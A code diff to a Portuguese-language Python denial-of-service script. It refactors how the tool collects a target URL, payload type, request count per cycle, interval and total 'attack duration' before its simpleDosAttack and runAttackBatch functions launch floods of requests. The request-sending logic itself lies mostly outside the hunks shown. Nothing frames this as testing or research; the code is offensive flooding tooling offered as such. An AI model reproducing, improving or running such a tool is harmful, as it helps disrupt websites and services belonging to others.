@@ -30,27 +30,29 @@ def getUserInputs():
     urlTarget = input("Digite a URL alvo: ")
     print("\nTipos de Payload: [1] None | [2] Form | [3] Multipart | [4] JSON | [5] Header")
     choice = input("Escolha o tipo: ")
-    typeMap = {"1": "none", "2": "form", "3": "multipart", "4": "json", "5": "header"}
-    payloadType = typeMap.get(choice, "none")
+    dataContent = None
+    if choice != "1":
+        dataContent = input("digite os dados de payload (ex: user=admin ou {{\"key\":\"val\"}}): ")
+    reqCount = int(input("Quantidade de requisições por ciclo: "))
+    waitTime = int(input("Intervalo entre ciclos (segundos): "))
+    totalDuration = int(input("Duração total do ataque (segundos): "))
+    return urlTarget, choice, dataContent, reqCount, waitTime, totalDuration
     
-    payloadData = None
-    if payloadType != "none":
-        payloadData = input(f"Digite os dados para {payloadType} (ex: user=admin ou {{\"key\":\"val\"}}): ")
+def prepareAttack(urlTarget, choice, dataContent, reqCount, waitTime, totalDuration):
+    typeMap = {"1": "none", "2": "form", "3": "multipart", "4": "json", "5": "header"}
     try:
-        reqCount = int(input("Quantidade de requisições por ciclo: "))
-        waitTime = int(input("Intervalo entre ciclos (segundos): "))
-        totalDuration = int(input("Duração total do ataque (segundos): "))
-        return {
-            "url":urlTarget, 
-            "count": reqCount, 
-            "delay": waitTime, 
-            "duration": totalDuration,
-            "type": payloadType,
-            "data": payloadData
+        return{
+
+             "url":urlTarget, 
+             "count": int(reqCount), 
+             "delay": int(waitTime), 
+             "duration": int(totalDuration),
+             "type": typeMap.get(choice, "none"),
+             "data": dataContent
         }
     except ValueError:
+        print("[-] Erro crítico: Count, Delay e Duration precisam ser números inteiros.")
         return None
-    
 
 def runAttackBatch(attackFunction, url, count, delay, pType, pData):
     currentBatch = []
@@ -64,7 +66,8 @@ def runAttackBatch(attackFunction, url, count, delay, pType, pData):
 
 def simpleDosAttack():
     # setupEnviroment()
-    data = getUserInputs()
+    dataInputs = getUserInputs()
+    data = prepareAttack(*dataInputs)
     if not data:
         return
     allProcesses = []
